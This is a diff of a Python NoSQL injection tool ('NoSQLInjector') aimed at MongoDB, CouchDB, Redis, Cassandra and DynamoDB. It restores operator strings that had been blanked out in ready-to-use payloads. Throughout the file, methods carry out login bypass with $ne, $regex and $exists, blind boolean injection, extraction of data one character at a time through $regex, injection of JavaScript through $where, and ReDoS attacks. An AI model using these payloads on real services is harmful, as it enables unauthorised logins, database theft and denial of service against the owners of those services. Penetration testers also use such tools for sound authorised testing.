@@ -1,4 +1,5 @@
 #!/usr/bin/env python
+# -*- coding: utf-8 -*-
 """
 GenSQL Technique: NoSQL Injection (MongoDB, CouchDB, Redis, Cassandra, DynamoDB)
 Author: Jeevraj
@@ -8,17 +9,17 @@ import re, json, urllib.request, urllib.parse, urllib.error, time, random, strin
 class NoSQLInjector:
     """Advanced NoSQL injection engine supporting MongoDB, CouchDB, Redis, and more."""
 
-    MONGO_OPERATORS = ["","","","","","","",
-                       "","","","","",""]
+    MONGO_OPERATORS = ["$ne", "$gt", "$gte", "$lt", "$lte", "$in", "$nin",
+                       "$regex", "$where", "$exists", "$all", "$size", "$mod"]
 
     DETECTION_PAYLOADS = {
         "mongodb": [
-            {"": ""},
-            {"": ".*"},
-            {"": "1==1"},
-            {"": "invalid_value_xyz_123"},
+            {"$ne": ""},
+            {"$regex": ".*"},
+            {"$where": "1==1"},
+            {"$ne": "invalid_value_xyz_123"},
         ],
-        "couchdb": ['"_id":{"":null}', "?key=%22%22"],
+        "couchdb": ['"_id":{"$gt":null}', "?key=%22%22"],
         "redis":   ["*","KEYS *","INFO server"],
         "cassandra":["' OR '1'='1","1 OR 1=1"],
         "dynamodb": ['{"ComparisonOperator":"EXISTS"}'],
@@ -46,29 +47,29 @@ class NoSQLInjector:
         self._findings = []
 
     # ── Core injection methods ────────────────────────────────────────────
-    def operator_injection(self, base_url, param, operator="", inject_value="invalid_xyz"):
+    def operator_injection(self, base_url, param, operator="$ne", inject_value="invalid_xyz"):
         """Inject MongoDB comparison operator into a JSON parameter."""
         payload = {param: {operator: inject_value}}
         return self._send_json(base_url, payload)
 
     def regex_injection(self, base_url, param, pattern=".*"):
-        """Inject  to match any value (auth bypass)."""
-        payload = {param: {"": pattern, "": "i"}}
+        """Inject $regex to match any value (auth bypass)."""
+        payload = {param: {"$regex": pattern, "$options": "i"}}
         return self._send_json(base_url, payload)
 
     def js_where_injection(self, base_url, js_code=None):
-        """Inject JavaScript via MongoDB  clause."""
+        """Inject JavaScript via MongoDB $where clause."""
         js = js_code or random.choice(self.JS_WHERE_PAYLOADS)
-        payload = {"": js}
+        payload = {"$where": js}
         return self._send_json(base_url, payload)
 
     def aggregation_injection(self, base_url, collection, field):
-        """Attempt aggregation pipeline injection via ."""
+        """Attempt aggregation pipeline injection via $match/$project/$limit."""
         payload = {
             "pipeline": [
-                {"": {}},
-                {"": {field: 1}},
-                {"": 100}
+                {"$match": {}},
+                {"$project": {field: 1}},
+                {"$limit": 100}
             ]
         }
         return self._send_json(base_url, payload)
@@ -77,19 +78,19 @@ class NoSQLInjector:
         """Store a malicious value then retrieve it to trigger second-order NoSQL injection."""
         store_resp = self._send_json(store_url, {param: payload_value})
         time.sleep(0.5)
-        retrieve_resp = self._send_json(retrieve_url, {param: {"": ".*"}})
+        retrieve_resp = self._send_json(retrieve_url, {param: {"$regex": ".*"}})
         return {"stored": store_resp, "retrieved": retrieve_resp}
 
     def redos_attack(self, base_url, param, pattern=None):
-        """ReDoS via crafted regex in  operator."""
+        """ReDoS via crafted regex in $regex operator."""
         pat = pattern or random.choice(self.REDOS_PATTERNS)
-        payload = {param: {"": pat}}
+        payload = {param: {"$regex": pat}}
         start = time.time()
         resp = self._send_json(base_url, payload)
         elapsed = time.time() - start
         return {"response": resp, "elapsed_ms": int(elapsed * 1000), "potential_redos": elapsed > 2.0}
 
-    def blind_boolean_nosql(self, base_url, param, true_op="", false_op=""):
+    def blind_boolean_nosql(self, base_url, param, true_op="$ne", false_op="$regex"):
         """Blind boolean-based NoSQL injection."""
         true_resp  = self.operator_injection(base_url, param, true_op, "")
         false_resp = self.operator_injection(base_url, param, false_op, "")
@@ -99,7 +100,7 @@ class NoSQLInjector:
     def detect_nosql_endpoint(self, response_body, response_headers):
         """Detect NoSQL-backed endpoint from error messages and headers."""
         indicators = {
-            "mongodb": [r"mongoerror",r"e11000 duplicate",r"bsontype",r"objectid",r""],
+            "mongodb": [r"mongoerror",r"e11000 duplicate",r"bsontype",r"objectid",r"\$where"],
             "couchdb": [r"couchdb",r"_id.*_rev",r"application/json.*_id"],
             "redis":   [r"redis",r"wrong number of arguments",r"ERR.*redis"],
             "cassandra":[r"cassandra",r"com\.datastax",r"cql.*error"],
@@ -120,7 +121,7 @@ class NoSQLInjector:
             found = False
             for ch in chars:
                 pattern = "^" + re.escape(extracted) + re.escape(ch)
-                payload = {param: {"": pattern}}
+                payload = {param: {"$regex": pattern}}
                 resp = self._send_json(base_url, payload)
                 if resp and self._is_true_response(resp):
                     extracted += ch
@@ -133,12 +134,12 @@ class NoSQLInjector:
     def auth_bypass_payloads(self, username_param="username", password_param="password"):
         """Generate auth bypass payloads for login forms."""
         return [
-            {username_param: {"": ""}, password_param: {"": ""}},
-            {username_param: "admin", password_param: {"": ""}},
-            {username_param: {"": "invalid"}, password_param: {"": "invalid"}},
-            {username_param: {"": "admin"}, password_param: {"": ".*"}},
-            {username_param: {"": True}, password_param: {"": True}},
-            {username_param: "admin", password_param: {"": ".*"}},
+            {username_param: {"$ne": ""}, password_param: {"$ne": ""}},
+            {username_param: "admin", password_param: {"$ne": ""}},
+            {username_param: {"$ne": "invalid"}, password_param: {"$ne": "invalid"}},
+            {username_param: {"$regex": "admin"}, password_param: {"$regex": ".*"}},
+            {username_param: {"$exists": True}, password_param: {"$exists": True}},
+            {username_param: "admin", password_param: {"$regex": ".*"}},
         ]
 
     # ── Internal helpers ──────────────────────────────────────────────────
